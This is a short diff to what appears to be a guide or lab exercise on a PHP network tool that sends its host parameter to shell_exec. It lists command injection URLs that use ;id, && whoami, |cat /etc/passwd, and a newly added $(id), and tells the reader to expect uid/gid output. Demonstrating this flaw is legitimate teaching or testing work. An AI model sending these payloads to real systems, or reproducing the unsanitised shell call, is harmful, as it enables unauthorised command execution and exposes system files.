@@ -71,6 +71,7 @@ $output = shell_exec($cmd . ' 2>&1');
 /network_tool.php?host=127.0.0.1;id
 /network_tool.php?host=127.0.0.1%20%26%26%20whoami
 /network_tool.php?host=127.0.0.1|cat+/etc/passwd
+/network_tool.php?host=$(id)
 ```
 
 You should see command output (e.g. `uid=... gid=...`) appended below the
